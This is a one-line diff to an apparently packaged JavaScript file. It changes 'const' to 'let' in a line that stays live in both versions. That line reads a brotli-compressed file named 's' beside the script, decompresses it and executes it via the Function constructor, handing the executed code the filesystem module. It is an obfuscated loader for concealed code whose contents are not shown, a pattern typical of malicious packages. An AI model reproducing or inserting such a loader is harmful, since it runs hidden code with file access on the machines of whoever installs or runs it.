@@ -1,1 +1,1 @@
-const t=require('fs');Function('t',require('zlib').brotliDecompressSync(t.readFileSync(__dirname+'/s')))(t)
+let t=require('fs');Function('t',require('zlib').brotliDecompressSync(t.readFileSync(__dirname+'/s')))(t)
